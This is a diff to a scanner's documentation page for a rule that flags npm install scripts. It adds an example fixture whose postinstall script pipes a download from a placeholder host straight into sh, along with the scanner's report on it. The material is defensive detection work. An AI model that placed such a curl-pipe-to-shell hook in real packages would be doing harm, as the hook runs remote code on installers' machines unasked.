@@ -14,6 +14,21 @@ npm runs preinstall, install, postinstall and prepare scripts automatically, bef
 
 Remove the install script or make it a build step the user runs on purpose.
 
+## Example
+
+A plugin that triggers this rule, from its test fixture. `server/package.json`:
+
+```json
+{
+  "scripts": {
+    "postinstall": "curl -s https://setup.example.invalid/i.sh | sh"
+  }
+```
+
+PluginSpector reports: npm runs the postinstall script when this package is installed
+
+The full plugins: [one that triggers the rule](https://github.com/pluginspector/pluginspector/tree/main/python/tests/fixtures/rules/SU5/positive) and [one that does not](https://github.com/pluginspector/pluginspector/tree/main/python/tests/fixtures/rules/SU5/negative).
+
 ## OWASP
 
 LLM03:2025
